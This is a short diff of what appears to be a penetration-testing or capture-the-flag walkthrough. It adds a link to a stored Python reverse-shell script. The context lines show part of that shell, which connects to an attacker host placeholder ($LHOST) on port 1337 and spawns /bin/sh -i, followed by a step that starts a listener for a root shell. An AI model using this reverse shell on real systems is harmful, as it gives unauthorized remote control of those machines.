@@ -270,6 +270,8 @@ s.connect(("$LHOST", 1337))
 subprocess.call(["/bin/sh", "-i"])
 ```
 
+The recorded payload is stored as [python-reverse-shell-pty.py](../../../scripts/reverse-shells/python-reverse-shell-pty.py).
+
 Listener + wait:
 ```bash
 # What it does: start a listener for the root reverse shell.
